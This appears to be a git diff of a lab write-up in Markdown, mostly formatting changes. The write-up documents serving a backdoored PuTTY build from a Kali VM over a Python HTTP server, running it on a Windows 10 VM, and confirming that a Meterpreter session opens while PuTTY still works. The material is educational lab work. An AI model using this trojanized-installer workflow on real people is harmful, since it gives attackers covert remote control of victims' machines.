@@ -315,7 +315,7 @@ echo -e "search cyber.local\nnameserver 10.0.17.2\nnameserver 8.8.8.8" | sudo te
 <img width="847" height="347" alt="image" src="https://github.com/user-attachments/assets/3e61bc63-aada-4109-ab76-67f987dd30e8" />
 
 
-#### Retry wget command (using `sudo` this time to avoid `Permission Denial`):
+#### Retry `wget` command (using `sudo` this time to avoid `Permission Denial`):
 * Output Screenshot:
 <img width="869" height="773" alt="image" src="https://github.com/user-attachments/assets/1fbbea38-51bf-442b-a2a4-67b5ab46d7bb" />
 
@@ -352,6 +352,8 @@ exploit
 * Output Screenshot:
 <img width="731" height="380" alt="image" src="https://github.com/user-attachments/assets/f1b0c2bb-ceb0-473a-a576-1e139a6ab50d" />
 
+***
+
 
 
 * Get HTTP Server to run in a fresh terminal via the `/var/www` path:
@@ -362,6 +364,8 @@ python3 -m http.server 8000
 * Output Screenshot:
 <img width="756" height="597" alt="image" src="https://github.com/user-attachments/assets/d15c7c27-b73c-40a7-be54-7e267f3b93cf" />
 
+***
+
 
 * In Windows VM browser type:
 ```
@@ -371,14 +375,21 @@ http://10.0.17.25:8000/puttyX.exe
 * Output Screenshot if the server wasn't started via `/var/www`:
 <img width="1036" height="451" alt="image" src="https://github.com/user-attachments/assets/f90934fc-4475-4845-8937-b571234178b5" />
 
+***
+
 5. Execute the backdoored program on your Windows 10 VM  
 
 ### Correct Output:
 <img width="954" height="223" alt="image" src="https://github.com/user-attachments/assets/16d58956-0679-4ebc-bd49-35dc55c92689" />
 
+***
+
 * On Windows Download and Start the **_special_** version of `Putty`:
 <img width="570" height="422" alt="image" src="https://github.com/user-attachments/assets/255d3030-eee2-4da1-abd8-832c3ade0b30" />
+
 <img width="552" height="536" alt="image" src="https://github.com/user-attachments/assets/0a0b231f-4305-4e84-b929-4e3ff82ecbb9" />
+
+***
 
 
 
@@ -386,6 +397,8 @@ http://10.0.17.25:8000/puttyX.exe
 6. Verify that a Meterpreter session is established:
 * Back on Kali, ensure the session is opened:
 <img width="765" height="459" alt="image" src="https://github.com/user-attachments/assets/b23540c2-8079-4ee6-abb2-e683eeb42e96" /> 
+
+***
 
 7. Verify that the original program still functions normally for the end user:
 #### In the `Backdoored` Putty, the easiest SSH target is my Kali VM itself:
@@ -405,9 +418,13 @@ sudo systemctl enable --now ssh
 * Output Screenshot:
 <img width="927" height="632" alt="image" src="https://github.com/user-attachments/assets/f6317731-95f6-4f17-aa6b-fd9c227ce842" />
 
+***
+
 
 * In the Backdoored Putty Session:
 <img width="553" height="536" alt="image" src="https://github.com/user-attachments/assets/1202368b-45a7-4b40-9d4c-0f649b89795c" />
+
+***
 
 * Output Screenshot:
 <img width="813" height="376" alt="image" src="https://github.com/user-attachments/assets/2c7d3387-f680-4215-bdeb-cebafe326aa5" />
